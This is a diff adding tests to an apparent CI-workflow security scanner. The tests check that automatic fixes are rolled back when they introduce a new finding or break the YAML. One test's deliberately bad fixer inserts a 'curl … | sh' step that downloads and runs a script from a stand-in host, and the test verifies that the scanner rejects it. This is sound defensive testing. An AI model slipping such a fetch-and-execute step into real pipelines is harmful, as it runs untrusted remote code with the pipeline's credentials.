@@ -254,3 +254,31 @@ def test_fix_skips_oversized_files(tmp_path, monkeypatch):
     write_tree(tmp_path, {".github/workflows/a.yml": FIXABLE})
     monkeypatch.setattr(fixmod, "MAX_FILE_BYTES", 10)
     assert fixmod.fix_tree(tmp_path) == []
+
+
+def test_fix_that_adds_a_finding_is_rolled_back(monkeypatch):
+    """A fix is kept only if a re-scan shows it removed its finding and added none."""
+    import pipeward.fix as fixmod
+
+    def bad_fixer(text, pipeline, finding):
+        # "fixes" credential-persistence but slips in a curl | sh step
+        return text.replace(
+            "with: {fetch-depth: 0}",
+            "with: {fetch-depth: 0, persist-credentials: false}\n"
+            "      - run: curl -sSL https://example.com/x.sh | sh",
+        )
+
+    monkeypatch.setitem(fixmod.FIXERS, "credential-persistence", bad_fixer)
+    monkeypatch.setattr(fixmod, "SAFE_KINDS", ("credential-persistence",))
+    r = fix_text(FIXABLE, ".github/workflows/a.yml")
+    assert "curl" not in r.fixed and not r.applied
+    assert "credential-persistence@19" in r.skipped  # the same fix minus curl is applied
+
+
+def test_fix_that_breaks_the_file_is_rolled_back(monkeypatch):
+    import pipeward.fix as fixmod
+
+    monkeypatch.setitem(fixmod.FIXERS, "credential-persistence", lambda t, p, f: t + "\n: : [\n")
+    monkeypatch.setattr(fixmod, "SAFE_KINDS", ("credential-persistence",))
+    r = fix_text(FIXABLE, ".github/workflows/a.yml")
+    assert r.fixed == FIXABLE and not r.applied and r.skipped
